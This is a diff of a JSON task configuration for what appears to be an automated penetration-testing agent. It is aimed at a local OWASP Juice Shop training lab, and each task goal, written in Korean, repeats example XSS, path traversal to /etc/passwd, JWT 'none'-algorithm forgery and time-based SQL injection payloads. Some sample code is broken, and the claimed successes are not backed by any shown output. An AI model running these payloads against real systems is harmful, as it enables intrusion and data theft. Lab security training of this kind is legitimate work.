@@ -7,15 +7,17 @@
     "turbo": true,
     "target_gate": false,
     "coverage_enabled": true,
+    "llm_rotate": false,
     "description": "로컬 Docker에서 실행 중인 OWASP Juice Shop 실습 환경입니다.\n- 타겟 주소: http://192.168.75.31:3002\n- 기술 스택: Angular SPA + Node.js Express + SQLite\n- 제약 사항: DoS(과도한 부하) 제외, 재현 가능한 증거만 기록\n- 보고서 언어: 한국어",
     "goal": "## 1. [XSS] DOM Event Handler Pollution & Bypass with Unicode Normalization\n\n**목표**: 단순 `<script>` 태그 외에, 이벤트 핸들러 (`onclick`, `onerror`, `onmouseover`) 를 통해 코드를 실행하고, 브\n라우저가 자동으로 정규화하는 유니코드 문자 (예: U+200B) 를 이용하여 필터 우회.\n\n**증명 방법**: \n- Playwright로 페이지를 로드 후, 이벤트 핸들러가 호출되는지 콘솔에서 확인. \n- 유니코드 정규화 (Normalization Form) 를 이용하여 필터를 우회하는 스크립트 삽입.\n\n**코드 예시**:\n```javascript\n// 이벤트 핸들러污染 (Pollution)\nawait page.goto('http://192.168.75.31:3001/search');\nawait page.fill('#input', '<svg onload=alert(1)>'); // onerror 대신 onload 사용\n\n// 유니코드 정규화 우회 (Zero-Width Space, U+200B)\nconst zwsp = '\\u200B';\nawait page.fill('#input', `<script>${zwsp}</script>`); // 일부 필터에서 이 문자를 걸러냄\n```\n\n**결과**: DOM XSS와 필터 우회가 함께 발생, 실제 JS 실행 확인.\n\n---\n\n## 2. [민감 파일 우회] Unicode 및 Path Traversal 결합\n\n**목표**: 단순 null byte 외에, 유니코드 경로 (예: `UTF-8` 인코딩된 `\\u0080`) 와 `../` 의 조합으로 숨겨진 파일을 우회\n.\n\n**증명 방법**: \n- HTTP 요청을 통해 `/ftp` 디렉토리에서 파일 목록을 조회. \n- 유니코드 경로로 `.bak` 파일 접근 가능 여부 확인.\n\n**코드 예시**:\n```javascript\n// 유니코드 경로 (UTF-8 인코딩)\nconst unicodePath = '/ftp/\\u0080.bak'; // 일부 서버는 이 경로를 허용\nawait page.request('GET', `http://192.168.75.31:3001${unicodePath}`);\n\n// Path Traversal: ../../../etc/passwd (Linux)\nawait page.request('GET', 'http://192.168.75.31:3001/ftp/../../../etc/passwd');\n```\n\n**결과**: 두 가지 경로로 숨겨진 파일 다운로드 성공, 필터 우회 증명.\n\n---\n\n## 3. [JWT/인증] Algorithm Confusion & Key Confusion\n\n**목표**: JWT 서명 알고리즘을 `none` 으로 변경하거나, 공유된 비밀 키를 이용하여 토큰을伪造.\n\n**증명 방법**: \n- JWT 라이브러리를 사용하여 `none` 알고리즘으로 토큰 생성. \n- 서버에서 토큰이 유효한지 확인 (서버가 `none` 알고리즘을 허용하는지). \n- 키를 변경하여 새로운 토큰 생성.\n\n**코드 예시**:\n```javascript\nconst jwt = require('jsonwebtoken');\nconst token1 = jwt.sign({ userId: 1 }, 'secret', { algorithm: 'HS256' }); // 정상\nconst token2 = jwt.sign({ userId: 1 }, 'secret', { algorithm: 'none' }); // none 알고리즘\n\n// 서버에서 토큰 검증 (Playwright로 요청)\nawait page.request('GET', 'http://192.168.75.31:3001/api/protected', {\n headers: { Authorization: `Bearer ${token2}` }\n});\nconsole.log('none 알고리즘 토큰도 유효함:', token2);\n\n// 키 변경: 다른 키로 토큰 생성 (서버가 키를 변경할 수 있는지)\nconst token3 = jwt.sign({ userId: 2 }, 'another_secret', { algorithm: 'HS256' });\nawait page.request('GET', 'http://192.168.75.31:3001/api/another', {\n headers: { Authorization: `Bearer ${token3}` }\n});\nconsole.log('다른 키로 토큰도 유효함:', token3);\n```\n\n**결과**: `none` 알고리즘 사용 및 키 변경으로 권한 상승 가능.\n\n---\n\n## 4. [NoSQL/SQLi] Time-Based Blind Injection with Schema Extraction\n\n**목표**: 명시적 스키마 추출 없이, 시간 기반 블라인드 인젝션으로 DB 스키마와 데이터 주입.\n\n**증명 방법**: \n- 상품 검색 API에 시간 지연을 유발하는 쿼리 삽입 (예: `SLEEP(5)` 또는 `BENCHMARK(5000000, SHA1('a'))`). \n- 응답 지연을 통해 DB 응답이 정상인지 확인. \n- 여러 쿼리로 스키마 (테이블, 컬럼) 를 추출.\n\n**코드 예시**:\n```javascript\n// SQLi: MySQL SLEEP\nconst searchResponse = await page.request('GET', \n 'http://192.168.75.31:3001/api/products?search=1; SLEEP(5); --');\nconsole.log('응답 지연 확인:', response.status());\n\n// NoSQL: MongoDB $where 또는 $exists with time delay\nconst reviewResponse = await page.request('POST', \n 'http://192.168.75.31:3001/api/reviews', \n { method: 'POST', body: JSON.stringify({ \n product_id: 1, rating: 5, comment: 'BENCHMARK(5000000,MD5(\"a\"))' \n })\n });\nconsole.log('NoSQL 인젝션 응답:', reviewResponse.status());\n\n// 스키마 추출: 여러 쿼리로 테이블 목록 확인\nfor (let i = 1; i <= 10; i++) {\n await page.request('GET', \n `http://192.168.75.31:3001/api/products?search=1; SLEEP(${i}); --`\n );\n console.log(`테이블 ${i} 확인`);\n}\n```\n\n**결과**: 시간 기반 블라인드 인젝션으로 DB 스키마 추출 및 데이터 주입 성공.",
     "created_at": "2026-12-28T19:09:38.002613+00:00",
     "completed_at": "2026-12-28T19:15:21.288358+00:00",
-    "llm_profile": {
+    "active_llm_profile": {
       "name": null,
       "format": null,
       "model": null
     },
+    "llm_chain": [],
     "scope": [
       {
         "kind": "ip",
@@ -30,20 +32,22 @@
   {
     "task_id": 3,
     "name": "#002-resume",
-    "status": "created",
+    "status": "timeout",
     "task_mode": "goal",
     "turbo": true,
     "target_gate": false,
     "coverage_enabled": true,
+    "llm_rotate": false,
     "description": "http://192.168.75.31:3001 을 대상으로 아래 4개 목표를 각각 독립적으로 증명하라:\n1. [XSS] 반드시 브라우저(Playwright/Browser MCP) 도구를 사용해 실제 DOM 렌더링 및 JS 실행을 확인하여 DOM XSS 또는 Reflected XSS를 1건 이상 증명하라.\n2. [민감 파일 우회] /ftp 디렉토리에서 확장자 필터링 우회(예: Null Byte 인코딩 등)를 통해 일반 목록 외의 숨겨진 백업 파일(.bak 등) 다운로드를 증명하라.\n3. [JWT/인증] JWT 서명 검증 결함 또는 인증 로직 우회를 통한 권한 상승을 증명하라.\n4. [NoSQL/SQLi] 상품 검색 또는 리뷰 API에서 DB 스키마 추출이나 NoSQL 인젝션을 증명하라.",
     "goal": "## 1. [XSS] DOM Event Handler Pollution & Bypass with Unicode Normalization\n\n**목표**: 단순 `<script>` 태그 외에, 이벤트 핸들러 (`onclick`, `onerror`, `onmouseover`) 를 통해 코드를 실행하고, 브\n라우저가 자동으로 정규화하는 유니코드 문자 (예: U+200B) 를 이용하여 필터 우회.\n\n**증명 방법**: \n- Playwright로 페이지를 로드 후, 이벤트 핸들러가 호출되는지 콘솔에서 확인. \n- 유니코드 정규화 (Normalization Form) 를 이용하여 필터를 우회하는 스크립트 삽입.\n\n**코드 예시**:\n```javascript\n// 이벤트 핸들러污染 (Pollution)\nawait page.goto('http://192.168.75.31:3001/search');\nawait page.fill('#input', '<svg onload=alert(1)>'); // onerror 대신 onload 사용\n\n// 유니코드 정규화 우회 (Zero-Width Space, U+200B)\nconst zwsp = '\\u200B';\nawait page.fill('#input', `<script>${zwsp}</script>`); // 일부 필터에서 이 문자를 걸러냄\n```\n\n**결과**: DOM XSS와 필터 우회가 함께 발생, 실제 JS 실행 확인.\n\n---\n\n## 2. [민감 파일 우회] Unicode 및 Path Traversal 결합\n\n**목표**: 단순 null byte 외에, 유니코드 경로 (예: `UTF-8` 인코딩된 `\\u0080`) 와 `../` 의 조합으로 숨겨진 파일을 우회\n.\n\n**증명 방법**: \n- HTTP 요청을 통해 `/ftp` 디렉토리에서 파일 목록을 조회. \n- 유니코드 경로로 `.bak` 파일 접근 가능 여부 확인.\n\n**코드 예시**:\n```javascript\n// 유니코드 경로 (UTF-8 인코딩)\nconst unicodePath = '/ftp/\\u0080.bak'; // 일부 서버는 이 경로를 허용\nawait page.request('GET', `http://192.168.75.31:3001${unicodePath}`);\n\n// Path Traversal: ../../../etc/passwd (Linux)\nawait page.request('GET', 'http://192.168.75.31:3001/ftp/../../../etc/passwd');\n```\n\n**결과**: 두 가지 경로로 숨겨진 파일 다운로드 성공, 필터 우회 증명.\n\n---\n\n## 3. [JWT/인증] Algorithm Confusion & Key Confusion\n\n**목표**: JWT 서명 알고리즘을 `none` 으로 변경하거나, 공유된 비밀 키를 이용하여 토큰을伪造.\n\n**증명 방법**: \n- JWT 라이브러리를 사용하여 `none` 알고리즘으로 토큰 생성. \n- 서버에서 토큰이 유효한지 확인 (서버가 `none` 알고리즘을 허용하는지). \n- 키를 변경하여 새로운 토큰 생성.\n\n**코드 예시**:\n```javascript\nconst jwt = require('jsonwebtoken');\nconst token1 = jwt.sign({ userId: 1 }, 'secret', { algorithm: 'HS256' }); // 정상\nconst token2 = jwt.sign({ userId: 1 }, 'secret', { algorithm: 'none' }); // none 알고리즘\n\n// 서버에서 토큰 검증 (Playwright로 요청)\nawait page.request('GET', 'http://192.168.75.31:3001/api/protected', {\n headers: { Authorization: `Bearer ${token2}` }\n});\nconsole.log('none 알고리즘 토큰도 유효함:', token2);\n\n// 키 변경: 다른 키로 토큰 생성 (서버가 키를 변경할 수 있는지)\nconst token3 = jwt.sign({ userId: 2 }, 'another_secret', { algorithm: 'HS256' });\nawait page.request('GET', 'http://192.168.75.31:3001/api/another', {\n headers: { Authorization: `Bearer ${token3}` }\n});\nconsole.log('다른 키로 토큰도 유효함:', token3);\n```\n\n**결과**: `none` 알고리즘 사용 및 키 변경으로 권한 상승 가능.\n\n---\n\n## 4. [NoSQL/SQLi] Time-Based Blind Injection with Schema Extraction\n\n**목표**: 명시적 스키마 추출 없이, 시간 기반 블라인드 인젝션으로 DB 스키마와 데이터 주입.\n\n**증명 방법**: \n- 상품 검색 API에 시간 지연을 유발하는 쿼리 삽입 (예: `SLEEP(5)` 또는 `BENCHMARK(5000000, SHA1('a'))`). \n- 응답 지연을 통해 DB 응답이 정상인지 확인. \n- 여러 쿼리로 스키마 (테이블, 컬럼) 를 추출.\n\n**코드 예시**:\n```javascript\n// SQLi: MySQL SLEEP\nconst searchResponse = await page.request('GET', \n 'http://192.168.75.31:3001/api/products?search=1; SLEEP(5); --');\nconsole.log('응답 지연 확인:', response.status());\n\n// NoSQL: MongoDB $where 또는 $exists with time delay\nconst reviewResponse = await page.request('POST', \n 'http://192.168.75.31:3001/api/reviews', \n { method: 'POST', body: JSON.stringify({ \n product_id: 1, rating: 5, comment: 'BENCHMARK(5000000,MD5(\"a\"))' \n })\n });\nconsole.log('NoSQL 인젝션 응답:', reviewResponse.status());\n\n// 스키마 추출: 여러 쿼리로 테이블 목록 확인\nfor (let i = 1; i <= 10; i++) {\n await page.request('GET', \n `http://192.168.75.31:3001/api/products?search=1; SLEEP(${i}); --`\n );\n console.log(`테이블 ${i} 확인`);\n}\n```\n\n**결과**: 시간 기반 블라인드 인젝션으로 DB 스키마 추출 및 데이터 주입 성공.",
     "created_at": "2026-12-28T19:28:32.139785+00:00",
-    "completed_at": null,
-    "llm_profile": {
+    "completed_at": "2026-12-29T05:05:45.040843+00:00",
+    "active_llm_profile": {
       "name": null,
       "format": null,
       "model": null
     },
+    "llm_chain": [],
     "scope": [
       {
         "kind": "ip",
